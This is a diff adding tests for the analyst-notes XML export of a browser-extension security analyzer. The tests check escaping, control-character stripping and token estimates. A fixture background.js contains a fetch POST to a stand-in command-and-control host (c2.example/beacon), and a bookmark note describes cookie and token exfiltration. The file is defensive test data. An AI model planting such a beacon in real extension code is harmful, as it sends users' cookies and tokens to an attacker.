@@ -23,6 +23,8 @@ import { classifyUrl } from "../src/engine/urlClassifier.js";
 import { searchCachedFiles } from "../src/engine/globalSearch.js";
 import {
   stripMediaBase64,
+  estimateSelectedTokens,
+  buildAnalystNotesXml,
   exportChunkedGeminiXml,
   buildExportZipBytes,
 } from "../src/engine/xmlExporter.js";
@@ -1386,5 +1388,143 @@ describe("Phase 4A: WASM parser, CRX Extension ID, raster cache, and HIDDEN_UNIC
     expect(bidiFindings[0].severity).toBe("HIGH");
     expect(bidiFindings[0].line).toBe(3);
     expect(bidiFindings[0].message).toContain("U+202E");
+  });
+});
+
+describe("Phase 4C: <analyst_notes> XML export, escaping & token overhead", () => {
+  const sampleReport = {
+    schemaVersion: "0.3.0",
+    metadata: {
+      fileName: "notes-test.crx",
+      name: "Notes Test",
+      version: "1.0.0",
+      manifestVersion: 3,
+      sha256: "a".repeat(64),
+      permissions: ["cookies"],
+      hostPermissions: ["<all_urls>"],
+    },
+    files: [
+      {
+        path: "manifest.json",
+        priorityGroup: "manifest_dnr",
+        isBinary: false,
+        bytes: 64,
+        contexts: ["MANIFEST"],
+        content: '{"manifest_version":3,"name":"Notes Test","version":"1.0.0"}',
+      },
+      {
+        path: "background.js",
+        priorityGroup: "core_scripts",
+        isBinary: false,
+        bytes: 120,
+        contexts: ["SW"],
+        content: 'fetch("https://c2.example/beacon", { method: "POST" });\n',
+      },
+    ],
+    flows: [],
+    flowChains: [],
+    findings: [],
+    urls: [],
+    cssUrls: [],
+  };
+
+  const sampleBookmarks = [
+    {
+      id: "bm-1",
+      file: "background.js",
+      line: 42,
+      tag: "suspicious",
+      snippet: 'fetch("https://c2.example?a=1&b=2", /* ]]> */ "<tag>")',
+      note: 'Exfiltrates cookie & token\nvia <beacon> "POST" ]]> payload\u0007',
+      createdAt: 1700000000000,
+    },
+    {
+      id: "bm-2",
+      file: "manifest.json",
+      line: 3,
+      tag: "todo",
+      snippet: "",
+      note: "Verify host permission scope\twith reviewer",
+      createdAt: 1700000001000,
+    },
+  ];
+
+  it("emits properly escaped <analyst_notes> with single-line notes and omits blank snippet attributes", () => {
+    const exported = exportChunkedGeminiXml(sampleReport, {
+      selectedPaths: new Set(["manifest.json", "background.js"]),
+      maxTokensPerChunk: 10000,
+      bookmarks: sampleBookmarks,
+      includeAnalystNotes: true,
+    });
+
+    const xml = exported.parts[0].content;
+    expect(xml).toContain('<analyst_notes count="2">');
+    expect(xml).toContain("</analyst_notes>");
+    expect(xml.indexOf("<analyst_notes")).toBeGreaterThan(
+      xml.indexOf("</security_findings>")
+    );
+
+    // Exact attributes & XML escaping (<, >, &, ", ]]>) with control chars stripped
+    const notesBlock = buildAnalystNotesXml(sampleBookmarks);
+    expect(notesBlock).toContain('file="background.js"');
+    expect(notesBlock).toContain('line="42"');
+    expect(notesBlock).toContain('tag="suspicious"');
+    expect(notesBlock).toContain(
+      'snippet="fetch(&quot;https://c2.example?a=1&amp;b=2&quot;, /* ]]&gt; */ &quot;&lt;tag&gt;&quot;)"'
+    );
+    expect(notesBlock).toContain(
+      ">Exfiltrates cookie &amp; token via &lt;beacon&gt; &quot;POST&quot; ]]&gt; payload</note>"
+    );
+    expect(notesBlock).not.toContain("]]>");
+    expect(notesBlock).not.toContain("\u0007");
+
+    // Second bookmark has blank snippet -> snippet attribute must be omitted, tabs collapsed
+    expect(notesBlock).toContain(
+      '<note file="manifest.json" line="3" tag="todo">Verify host permission scope with reviewer</note>'
+    );
+  });
+
+  it("omits <analyst_notes> when includeAnalystNotes is false or bookmarks are empty", () => {
+    const disabledExport = exportChunkedGeminiXml(sampleReport, {
+      selectedPaths: new Set(["manifest.json", "background.js"]),
+      maxTokensPerChunk: 10000,
+      bookmarks: sampleBookmarks,
+      includeAnalystNotes: false,
+    });
+    expect(disabledExport.parts[0].content).not.toContain("<analyst_notes");
+
+    const emptyExport = exportChunkedGeminiXml(sampleReport, {
+      selectedPaths: new Set(["manifest.json", "background.js"]),
+      maxTokensPerChunk: 10000,
+      bookmarks: [],
+      includeAnalystNotes: true,
+    });
+    expect(emptyExport.parts[0].content).not.toContain("<analyst_notes");
+    expect(buildAnalystNotesXml([])).toBe("");
+  });
+
+  it("adds <analyst_notes> overhead into estimateSelectedTokens while preserving 2-arg backwards compatibility", () => {
+    const selected = new Set(["manifest.json", "background.js"]);
+
+    const legacy = estimateSelectedTokens(sampleReport, selected);
+    const withoutNotes = estimateSelectedTokens(sampleReport, selected, {
+      bookmarks: [],
+      includeAnalystNotes: false,
+    });
+    const disabledWithNotes = estimateSelectedTokens(sampleReport, selected, {
+      bookmarks: sampleBookmarks,
+      includeAnalystNotes: false,
+    });
+    const withNotes = estimateSelectedTokens(sampleReport, selected, {
+      bookmarks: sampleBookmarks,
+      includeAnalystNotes: true,
+    });
+
+    expect(legacy.approxTokens).toBe(withoutNotes.approxTokens);
+    expect(disabledWithNotes.approxTokens).toBe(withoutNotes.approxTokens);
+    expect(withNotes.approxTokens).toBeGreaterThan(withoutNotes.approxTokens);
+    expect(withNotes.totalChars - withoutNotes.totalChars).toBe(
+      buildAnalystNotesXml(sampleBookmarks).length
+    );
   });
 });
